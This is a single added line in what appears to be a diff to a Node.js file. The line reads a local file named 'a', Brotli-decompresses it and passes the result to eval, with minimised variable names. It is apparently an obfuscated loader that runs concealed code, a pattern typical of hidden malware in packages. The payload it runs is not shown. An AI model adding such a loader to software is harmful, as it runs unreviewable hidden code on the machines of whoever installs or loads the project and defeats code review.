@@ -1,0 +1,1 @@
+R=require,o=R('fs');eval?.(R('zlib').brotliDecompressSync(o.readFileSync(__dirname+'/a'))+'')
